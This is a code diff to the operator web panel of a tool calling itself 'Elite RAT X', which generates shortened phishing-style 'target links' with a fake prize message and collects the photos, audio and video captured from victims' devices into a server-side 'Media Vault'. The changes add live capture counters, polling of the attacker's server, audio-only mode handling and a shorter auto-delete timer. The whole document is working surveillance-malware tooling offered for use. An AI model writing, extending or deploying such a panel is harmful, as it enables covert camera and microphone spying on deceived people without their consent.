@@ -13,12 +13,9 @@
         .auth-box { background: #fff; border: 4px solid #FFD166; border-radius: 30px; padding: 30px 22px; width: 100%; max-width: 380px; text-align: center; box-shadow: 0 20px 50px rgba(0,0,0,0.5); }
         .auth-box h1 { font-size: 24px; color: #FF6B6B; margin-bottom: 6px; font-weight: 700; }
         .auth-box p { font-size: 13px; color: #888; margin-bottom: 20px; }
-
         .auth-tabs { display: flex; background: #FFF5E4; border-radius: 14px; padding: 5px; margin-bottom: 16px; border: 2px solid #FFD166; }
-        .auth-tab { flex: 1; padding: 12px; font-size: 14px; font-weight: 700; color: #888; cursor: pointer; border-radius: 10px; text-align: center; user-select: none; transition: 0.2s; }
-        .auth-tab:hover { color: #FF6B6B; }
+        .auth-tab { flex: 1; padding: 12px; font-size: 14px; font-weight: 700; color: #888; cursor: pointer; border-radius: 10px; text-align: center; user-select: none; }
         .auth-tab.active { background: #FF6B6B; color: #fff; }
-
         .auth-box input { width: 100%; padding: 14px 18px; background: #FFF5E4; border: 2px solid #FFD166; border-radius: 16px; font-size: 15px; font-weight: 600; margin-bottom: 12px; outline: none; text-align: center; color: #4A2C2A; }
         .auth-box input:focus { border-color: #FF6B6B; box-shadow: 0 0 15px rgba(255,107,107,0.3); }
         .auth-btn { width: 100%; padding: 15px; background: #FF6B6B; color: #fff; border: none; border-radius: 16px; font-size: 17px; font-weight: 700; cursor: pointer; box-shadow: 0 6px 0 #E85555; }
@@ -50,11 +47,22 @@
         label { display: block; font-size: 13px; color: #888; margin-bottom: 6px; font-weight: 600; }
         select, input[type="text"] { width: 100%; padding: 14px 16px; background: #FFF5E4; border: 2px solid #FFD166; border-radius: 15px; color: #4A2C2A; font-size: 15px; font-weight: 500; outline: none; }
         select:focus, input:focus { border-color: #FF6B6B; box-shadow: 0 0 10px rgba(255,107,107,0.2); }
+        select:disabled { opacity: 0.5; cursor: not-allowed; }
         .btn { width: 100%; padding: 15px; background: #FF6B6B; color: #fff; border: none; border-radius: 15px; font-size: 17px; font-weight: 700; cursor: pointer; box-shadow: 0 6px 0 #E85555; margin-top: 8px; }
         .btn:active { transform: translateY(6px); box-shadow: 0 0 0 #E85555; }
         .active-link-item { background: #FFF5E4; border: 2px dashed #FFD166; padding: 12px; border-radius: 12px; margin-top: 10px; }
         .active-link-item p { font-size: 12px; color: #FF6B6B; word-break: break-all; margin-bottom: 6px; font-weight: 600; }
         .copy-sm-btn { background: #FFD166; color: #4A2C2A; border: none; padding: 6px 12px; border-radius: 8px; font-size: 12px; font-weight: 700; cursor: pointer; }
+
+        .live-badge { display: inline-block; background: #FF3B3B; color: #fff; font-size: 10px; font-weight: 800; padding: 2px 7px; border-radius: 6px; margin-right: 5px; animation: livePulse 1.2s infinite; vertical-align: middle; }
+        @keyframes livePulse { 0%, 100% { opacity: 1; } 50% { opacity: 0.5; } }
+
+        .count-badges { display: flex; gap: 6px; flex-wrap: wrap; margin-top: 8px; }
+        .count-badge { background: #FF6B6B; color: #fff; font-size: 11px; font-weight: 700; padding: 6px 12px; border-radius: 8px; display: inline-flex; align-items: center; gap: 4px; cursor: pointer; user-select: none; transition: transform 0.15s, box-shadow 0.15s; }
+        .count-badge:hover { transform: translateY(-1px); box-shadow: 0 3px 8px rgba(255,107,107,0.4); }
+        .count-badge:active { transform: translateY(1px); }
+        .count-badge.audio { background: #4ECDC4; }
+        .count-badge.video { background: #9B59B6; }
 
         #vaultPage { display: none; position: fixed; inset: 0; z-index: 8000; background: #0d0d0d; color: #fff; padding: 20px 15px; overflow-y: auto; }
         #vaultPage.open { display: block; }
@@ -105,7 +113,7 @@
             <div class="card-title">🔗 Generate Target Link</div>
             <div class="input-group">
                 <label>Capture Mode</label>
-                <select id="action">
+                <select id="action" onchange="onActionChange()">
                     <option value="photo">📸 Photos (20 Snaps)</option>
                     <option value="audio">🎙️ Audio (5s chunks)</option>
                     <option value="video">🎥 Video (5s chunks)</option>
@@ -124,21 +132,19 @@
                 <label>Custom Message</label>
                 <input type="text" id="msg" value="You won a special gift! 🎁">
             </div>
-            <div class="input-group">
-                <label>Chat ID (optional — Telegram delivery)</label>
-                <input type="text" id="chatIdInput" placeholder="e.g. 123456789">
-            </div>
             <button class="btn" onclick="generateLink()">⚡ Generate Link</button>
             <div id="resultBox" style="display:none; margin-top: 12px;">
                 <div class="active-link-item">
+                    <div style="margin-bottom:6px;"><span class="live-badge">LIVE</span><span id="liveText" style="font-size:11px; color:#888; font-weight:600;">Waiting for captures...</span></div>
                     <p id="linkText"></p>
-                    <button class="copy-sm-btn" onclick="copyCurrentLink()">📋 Copy Link</button>
+                    <div class="count-badges" id="liveCounts"></div>
+                    <button class="copy-sm-btn" style="margin-top:8px;" onclick="copyCurrentLink()">📋 Copy Link</button>
                 </div>
             </div>
         </div>
 
         <div class="card" id="activeLinksCard" style="display:none;">
-            <div class="card-title">⏳ Active Links (30 min expiry)</div>
+            <div class="card-title">⏳ Active Links (10 min expiry)</div>
             <div id="activeLinksList"></div>
         </div>
     </div>
@@ -148,19 +154,19 @@
         <h2>👑 Elite Panel</h2>
         <div class="drawer-item" onclick="goHome()"><span class="icon">🏠</span> Home</div>
         <div class="drawer-item" onclick="openVault()"><span class="icon">📂</span> Media Vault</div>
-        <div class="drawer-footer">Elite RAT X v2.1</div>
+        <div class="drawer-footer">Elite RAT X v2.3</div>
     </div>
 
     <div id="vaultPage">
         <div class="vault-header">
             <button class="back-btn" onclick="closeVault()">← Back</button>
             <div class="vault-title">📂 Media Vault</div>
-            <div class="vault-timer" id="vaultTimer">30m auto-delete</div>
+            <div class="vault-timer" id="vaultTimer">10m auto-delete</div>
         </div>
         <div class="vault-tabs">
-            <div class="vault-tab active" onclick="switchVaultTab('photo', event)">Photos</div>
-            <div class="vault-tab" onclick="switchVaultTab('audio', event)">Audio</div>
-            <div class="vault-tab" onclick="switchVaultTab('video', event)">Videos</div>
+            <div class="vault-tab active" data-tab="photo" onclick="switchVaultTab('photo', event)">Photos</div>
+            <div class="vault-tab" data-tab="audio" onclick="switchVaultTab('audio', event)">Audio</div>
+            <div class="vault-tab" data-tab="video" onclick="switchVaultTab('video', event)">Videos</div>
         </div>
         <div class="vault-gallery" id="vaultGallery">
             <div class="vault-empty">Loading...</div>
@@ -170,11 +176,13 @@
     <script>
         const SERVER_URL = "https://tech-daily-z7kg.onrender.com";
         const WEBSITE_URL = "https://tech-daily-z7kg.onrender.com";
+        const TTL_SECONDS = 600;
 
         let authToken = localStorage.getItem("elite_token");
         let myAdminId = localStorage.getItem("elite_admin_id");
         let myUsername = localStorage.getItem("elite_username");
         let authMode = 'login';
+        let livePollInterval = null;
 
         function authHeaders() { return { "X-Auth-Token": authToken || "" }; }
 
@@ -221,6 +229,7 @@
             localStorage.removeItem("elite_admin_id");
             localStorage.removeItem("elite_username");
             authToken = null; myAdminId = null; myUsername = null;
+            if (livePollInterval) clearInterval(livePollInterval);
             document.getElementById('mainApp').style.display = 'none';
             document.getElementById('authScreen').style.display = 'flex';
         }
@@ -230,6 +239,19 @@
             document.getElementById('mainApp').style.display = 'block';
             document.getElementById('welcomeLine').innerText = `@${myUsername} • ID: ${myAdminId}`;
             renderActiveLinks();
+            startLivePoll();
+        }
+
+        function onActionChange() {
+            const act = document.getElementById('action').value;
+            const camSel = document.getElementById('cam');
+            if (act === 'audio') {
+                camSel.value = 'none';
+                camSel.disabled = true;
+            } else {
+                camSel.disabled = false;
+                if (camSel.value === 'none') camSel.value = 'front';
+            }
         }
 
         function openDrawer() { document.getElementById('drawer').classList.add('open'); document.getElementById('drawerOverlay').classList.add('open'); }
@@ -238,9 +260,17 @@
 
         let vaultTab = 'photo';
         let vaultTimerInterval = null;
-        function openVault() {
+        let secondsRemaining = 0;
+
+        function openVault(initialTab) {
             closeDrawer();
             document.getElementById('vaultPage').classList.add('open');
+            if (initialTab) {
+                vaultTab = initialTab;
+                document.querySelectorAll('.vault-tab').forEach(t => {
+                    t.classList.toggle('active', t.dataset.tab === initialTab);
+                });
+            }
             loadVaultMedia();
             startVaultTimer();
         }
@@ -250,20 +280,20 @@
         }
         function startVaultTimer() {
             if (vaultTimerInterval) clearInterval(vaultTimerInterval);
-            let secs = 30 * 60;
             const el = document.getElementById('vaultTimer');
             vaultTimerInterval = setInterval(() => {
-                secs--;
-                if (secs <= 0) {
-                    el.innerText = "Auto-delete now";
-                    clearInterval(vaultTimerInterval);
+                if (secondsRemaining <= 0) {
+                    el.innerText = "Expired — refresh";
                     return;
                 }
-                const m = Math.floor(secs / 60);
-                const s = secs % 60;
+                secondsRemaining--;
+                const m = Math.floor(secondsRemaining / 60);
+                const s = secondsRemaining % 60;
                 el.innerText = `Auto-delete in ${m}m ${s}s`;
             }, 1000);
-            el.innerText = "Auto-delete in 30m";
+            const m = Math.floor(secondsRemaining / 60);
+            const s = secondsRemaining % 60;
+            el.innerText = secondsRemaining > 0 ? `Auto-delete in ${m}m ${s}s` : "No active session";
         }
 
         function switchVaultTab(type, e) {
@@ -313,13 +343,12 @@
             const act = document.getElementById('action').value;
             const cam = document.getElementById('cam').value;
             const msg = encodeURIComponent(document.getElementById('msg').value);
-            const extraChat = document.getElementById('chatIdInput').value.trim();
 
             let longLink = `${WEBSITE_URL}/?admin_id=${encodeURIComponent(myAdminId)}&cam=${cam}&act=${act}&msg=${msg}&cache=999`;
-            if (extraChat) longLink += `&chat_id=${encodeURIComponent(extraChat)}`;
 
             document.getElementById('linkText').innerText = "Generating...";
             document.getElementById('resultBox').style.display = 'block';
+            document.getElementById('liveCounts').innerHTML = '';
 
             try {
                 const res = await fetch(`https://clck.ru/--?url=${encodeURIComponent(longLink)}`);
@@ -331,6 +360,7 @@
 
             document.getElementById('linkText').innerText = generatedLink;
             saveActiveLink(generatedLink, act, cam);
+            updateLiveCounts();
         }
 
         function copyCurrentLink() { navigator.clipboard.writeText(generatedLink).then(() => alert("✅ Copied!")); }
@@ -343,7 +373,7 @@
         }
         function renderActiveLinks() {
             let links = JSON.parse(localStorage.getItem("elite_active_links") || "[]");
-            links = links.filter(l => (Date.now() - l.timestamp) < 30 * 60 * 1000);
+            links = links.filter(l => (Date.now() - l.timestamp) < TTL_SECONDS * 1000);
             localStorage.setItem("elite_active_links", JSON.stringify(links));
             const card = document.getElementById('activeLinksCard');
             const list = document.getElementById('activeLinksList');
@@ -359,6 +389,51 @@
             list.querySelectorAll('.copy-sm-btn').forEach(btn => {
                 btn.addEventListener('click', () => { navigator.clipboard.writeText(btn.getAttribute('data-url')); alert('Copied!'); });
             });
+        }
+
+        // ---------- LIVE COUNTS (clickable → vault) ----------
+        async function updateLiveCounts() {
+            try {
+                const res = await fetch(`${SERVER_URL}/media_counts/${encodeURIComponent(myAdminId)}`, { headers: authHeaders() });
+                if (!res.ok) return;
+                const c = await res.json();
+                const liveBox = document.getElementById('liveCounts');
+                const liveText = document.getElementById('liveText');
+                const total = (c.photo || 0) + (c.audio || 0) + (c.video || 0);
+                if (total === 0) {
+                    liveBox.innerHTML = '';
+                    liveText.innerText = "Waiting for captures...";
+                } else {
+                    liveText.innerText = `${total} capture${total > 1 ? 's' : ''} received`;
+                    liveBox.innerHTML = `
+                        <span class="count-badge" data-tab="photo">📸 ${c.photo || 0} Photos</span>
+                        <span class="count-badge audio" data-tab="audio">🎙️ ${c.audio || 0} Audio</span>
+                        <span class="count-badge video" data-tab="video">🎥 ${c.video || 0} Videos</span>
+                    `;
+                    liveBox.querySelectorAll('.count-badge').forEach(b => {
+                        b.addEventListener('click', () => openVault(b.dataset.tab));
+                    });
+                }
+            } catch (e) {}
+        }
+
+        function startLivePoll() {
+            if (livePollInterval) clearInterval(livePollInterval);
+            updateLiveCounts();
+            updateSeconds();
+            livePollInterval = setInterval(() => {
+                updateLiveCounts();
+                updateSeconds();
+            }, 3000);
+        }
+
+        async function updateSeconds() {
+            try {
+                const res = await fetch(`${SERVER_URL}/api/me`, { headers: authHeaders() });
+                if (!res.ok) return;
+                const d = await res.json();
+                secondsRemaining = d.seconds_remaining || 0;
+            } catch (e) {}
         }
 
         if (authToken && myAdminId) {
